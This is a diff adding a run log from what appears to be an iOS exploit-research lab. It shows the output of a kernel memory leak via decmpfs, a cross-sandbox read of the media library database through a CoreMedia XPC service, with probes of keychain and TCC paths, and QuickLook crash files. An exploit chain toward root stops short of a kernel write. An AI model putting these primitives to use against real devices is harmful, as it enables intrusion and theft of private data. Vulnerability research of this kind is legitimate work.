@@ -1,0 +1,127 @@
+[21:32:15] === non_graphics_hunt === log=/path/to/sptm-lab/results/non_graphics_hunt_20261104_213215.log
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+helper: already serving SPTM on :5350
+[21:32:15] --- NECP 112507 reach ---
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+necpfuzz — bounded NECP/MPTCP setsockopt probe (112507 reachability)
+  OK level=0x6 opt=0x20 (TCP_MULTIPATH?) blob=nested_tags len=254
+  OK level=0x6 opt=0x80 (IPPROTO_6_0x80) blob=tlv_len204 len=207
+  OK level=0x6 opt=0x80 (IPPROTO_6_0x80) blob=tlv_len300 len=303
+  OK level=0x6 opt=0x80 (IPPROTO_6_0x80) blob=tlv_tag_cb len=19
+  OK level=0x6 opt=0x80 (IPPROTO_6_0x80) blob=nested_tags len=254
+  PF_SYSTEM/SYSPROTO_CONTROL socket: fd=589 (opened)
+  summary: 5 setsockopt OK on TCP fd (non-default errno counts above)
+  note: parser reachability for 112507 still requires MPTCP subflow + resolver TLV path [I]
+[21:32:15] --- decmpfs 113910 (one vector) ---
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+=== decmpfs repeat start (x1) ===
+r1 chunked-produce0-one: stat=131072 read=131072B other=4594 small-int=11 user-range=29 zero=11750
+=== decmpfs repeat end ===
+[21:32:15] --- fdleak cross-sandbox read sanity ---
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+CMFdLeak — CoreMedia bytestream XPC descriptor vending
+service: com.apple.coremedia.mediaplaybackd.bytestream.xpc
+target : /var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb
+CONTROL: our own open() DENIED errno=1 (Operation not permitted)
+bind:
+  19/19 symbols resolved (5 Fig* in CoreMedia, 14 in libxpc)
+handshake:
+  connection created + resumed (lazy: proves nothing alone)
+  leg '.rp1' -> dictionary err=0
+  leg '.rp2' recipient=0 -> dictionary err=0
+  leg '.org' begin=0 -> dictionary err=0
+  leg '.org' complete=0 origin=true
+  established=true replyTypes=[dictionary, dictionary, dictionary]
+vend: ok=true fd=19
+  ObjectID=852903264293766913 EntireLength=0 ServerPID=0
+  fstat: size=839680 uid=501 isDir=false
+  pread(64B): 53514c69746520666f726d6174203300100002020040202000000013000000cd000000c500000004000002900000000400000000000000000000000100249f3c
+  ascii: SQLite format 3......@  .....................................$.<
+  drained 839680/839680 B (complete) sha256=8dd51a53b791673dac69c4adc5288ffc93dd4cca1df37b3bfe419abe7e154b55
+probes (6):
+  exists-denied   /private/var/mobile/Library/TCC/TCC.db
+  exists-denied   /private/var/Keychains/keychain-2.db
+  exists-denied   /private/var/mobile/Library/Safari
+  exists-denied   /private/var/mobile/Media/DCIM
+  VENDED(fd)      /private/var/mobile/Media/iTunes_Control/iTunes
+  absent          /nonexistent/cinder27-control
+done (this process survived; that alone is not a finding)
+[21:32:15] --- IOSurface table-A sel 17 async pin (112477 class) ---
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+ioscall: svc=IOSurfaceRoot sel=17 mode=async (table-A pin) type=0 w0=0 w1=0 w2=0
+  IOServiceOpen kr=0x00000000 conn=0x7f8f
+  shape scalarIn=0 structIn=24 scalarOut=0 structOut=0
+  ASYNC sel 17 -> 0x00000000
+  0x0=success  0xe00002c2=BadArgument  0xe00002c7=Unsupported  0xe00002bc=Error/NotOpen
+[21:32:15] --- linked chain (no lpheic) ---
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+chain: linked primitive run (24A446) mode=quick-noheic
+  S2b LEAK  — decmpfs hostile read (CVE-2026-113910)
+  S3+S4     — qltest shading oracle via fdleak CrashReporter (CVE-2026-112611)
+  S2 CHECK  — fdleak MediaLibrary.sqlitedb control
+  S5        — not in this command (no kernel write)
+
+=== S2b decmpfs repeat 1 chunked-produce0-one ===
+=== decmpfs repeat start (x1) ===
+r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=280 other=6969 small-int=424 user-range=3 zero=8708  KR: +0x4070=0xfffffffffffffff8 +0x4078=0xfffffffffffffff0 +0x40f0=0xffffffffffffff18 +0x4128=0xffffffffffffff22 +0x4138=0xffffffffffffff90 +0x4150=0xfffffffffffffeb8 +0x4180=0xffffffffffffffaa +0x41b0=0xfffffffffffffe58 +0x41b8=0xfffffffffffffe50 +0x5068=0xffffffff000005c6 +0x5110=0xfffffffffffff1a0 +0x5260=0xffffffffffffeda8
+=== decmpfs repeat end ===
+decmpfs leak-summary: latest kernel-classified qwords [O]
+  1793797586.212     +0x4750 0xffffffffffffffff (kernel-data/other?)
+  1793797586.212     +0x4760 0xffffffffffffffff (kernel-data/other?)
+  1793797586.212     +0x4770 0xffffffffffffffff (kernel-data/other?)
+  1793797586.213     +0x4780 0xffffffffffffffff (kernel-data/other?)
+  1793797707.684 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=438 other=22 small-int=68 user-range=36 zero=15820  KR: +0x6f90=0xffffffffffffffff +0x7030=0xffffffff00000001 +0x8048=0xfffffffec4c598e0 +0x8050=0xfffffffea5132410 +0x8070=0xfffffffea947e5c0 +0x8078=0xfffffffe9ff7e910 +0x8080=0xfffffffe9fe1b930 +0x8088=0xfffffffe9fe1b988 +0x8098=0xfffffffec67a86b0 +0x80a0=0xfffffffec5ca15c8 +0x80c0=0xfffffffea1410c80 +0x80c8=0xfffffffec5496a40
+  1793797961.940 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=7 other=6192 small-int=243 user-range=257 zero=9685  KR: +0x51e0=0xffffffffffffffe8 +0x51e8=0xffffffffffffffe0 +0x51f0=0xfffffffffffffff8 +0x51f8=0xfffffffffffffff0 +0x5758=0xfffffffffff81920 +0x6390=0xfffffffffffdd878 +0x6d08=0xfffffffffffde394
+  1793809842.044 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=4 other=7580 small-int=11 user-range=7 zero=8782  KR: +0x6a60=0xfffffffc00205d00 +0x6ac0=0xfffffffc00205c00 +0x6b00=0xffffffff81000b00 +0x6c98=0xfffffffc249c0140
+  1793811479.027 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=1 other=4440 small-int=4 user-range=16 zero=11923  KR: +0xb7a8=0xfffffffc03ea5b00
+  1793814493.916 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=30 other=3600 small-int=159 user-range=16 zero=12579  KR: +0x07c8=0xffffffffffffff6e +0x07e0=0xfffffffffff30000 +0x0868=0xffffffffffe90000 +0x1900=0xffffffffffffffff +0x1920=0xffffffff7c000000 +0x20f8=0xffffffffff970000 +0x2808=0xffffffff50000000 +0x2818=0xffffffffffffffd0 +0x28a0=0xffffffffffffffd0 +0x28e8=0xffffffffffff2a00 +0x2958=0xffffffffffff7f00 +0x2a40=0xffffffff5c000000
+  1793814493.921 r2 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=25 other=7985 small-int=12 user-range=11 zero=8351  KR: +0xc7b8=0xfffffffffffffea0 +0xc7c0=0xfffffffffffffea0 +0xc7c8=0xfffffffffffffea0 +0xc7d0=0xfffffffffffffea0 +0xc7d8=0xfffffffffffffea0 +0xc7e0=0xfffffffffffffea0 +0xc7e8=0xfffffffffffffea0 +0xc830=0xfffffffffffffe98 +0xc908=0xfffffffffffffea0 +0xc910=0xfffffffffffffea0 +0xc918=0xfffffffffffffea0 +0xc920=0xfffffffffffffea0
+  1793826868.435 g r2: sprayed=12 ports=64 fill=0x42 pattern_hits=196 read=131072B kernel-data/other?=5 kernel-text?=3 other=6208 small-int=1 user-range=23 zero=10144  PTR: +0x0900=0xfffffff0000007da +0x3dd0=0xfffffff0057d0017 +0x3e48=0xfffffff00102001e
+  1793827935.854 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=280 other=6969 small-int=424 user-range=3 zero=8708  KR: +0x4070=0xfffffffffffffff8 +0x4078=0xfffffffffffffff0 +0x40f0=0xffffffffffffff18 +0x4128=0xffffffffffffff22 +0x4138=0xffffffffffffff90 +0x4150=0xfffffffffffffeb8 +0x4180=0xffffffffffffffaa +0x41b0=0xfffffffffffffe58 +0x41b8=0xfffffffffffffe50 +0x5068=0xffffffff000005c6 +0x5110=0xfffffffffffff1a0 +0x5260=0xffffffffffffeda8
+decmpfs leak-summary: for chain S2b → S5 (needs kernel write partner)
+
+=== S3+S4 qltest (Ping-2o shading + control) ===
+qltest: 2 file(s), hold 4s
+  crash_shading_type5.pdf new-crashes 4  crashed: QuickLookUIExtension-2026-11
+      QuickLookUIExtension-2026-11(uid=?)
+      QuickLookUIExtension-2026-11(uid=?)
+      QuickLookUIExtension-2026-11(uid=?)
+      QuickLookUIExtension-2026-11(uid=?)
+  control_shading_type5.pdf new-crashes 0
+=== S2 fdleak sanity (cross-sandbox read) ===
+CMFdLeak — CoreMedia bytestream XPC descriptor vending
+service: com.apple.coremedia.mediaplaybackd.bytestream.xpc
+target : /private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb
+CONTROL: our own open() DENIED errno=1 (Operation not permitted)
+bind:
+  19/19 symbols resolved (5 Fig* in CoreMedia, 14 in libxpc)
+handshake:
+  connection created + resumed (lazy: proves nothing alone)
+  leg '.rp1' -> dictionary err=0
+  leg '.rp2' recipient=0 -> dictionary err=0
+  leg '.org' begin=0 -> dictionary err=0
+  leg '.org' complete=0 origin=true
+  established=true replyTypes=[dictionary, dictionary, dictionary]
+vend: ok=true fd=596
+  ObjectID=852903264293768449 EntireLength=0 ServerPID=0
+  fstat: size=839680 uid=501 isDir=false
+  pread(64B): 53514c69746520666f726d6174203300100002020040202000000013000000cd000000c500000004000002900000000400000000000000000000000100249f3c
+  ascii: SQLite format 3......@  .....................................$.<
+  drained 839680/839680 B (complete) sha256=8dd51a53b791673dac69c4adc5288ffc93dd4cca1df37b3bfe419abe7e154b55
+probes (6):
+  exists-denied   /private/var/mobile/Library/TCC/TCC.db
+  exists-denied   /private/var/Keychains/keychain-2.db
+  exists-denied   /private/var/mobile/Library/Safari
+  exists-denied   /private/var/mobile/Media/DCIM
+  VENDED(fd)      /private/var/mobile/Media/iTunes_Control/iTunes
+  absent          /nonexistent/cinder27-control
+done (this process survived; that alone is not a finding)
+
+chain: skipped lpheic (112621 may SIGSEGV the app — run `lpheic` alone)
+
+chain: done — compose S2b leak + S4 OOB does NOT yield uid 0;
+       missing link = kernel write (SPTM §4E / stage C).
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+uid=501(mobile) euid=501(mobile) gid=501(mobile)
+(not root — stage C's kernel-write ucred patch has not landed)
+[21:32:26] done → /path/to/sptm-lab/results/non_graphics_hunt_20261104_213215.log
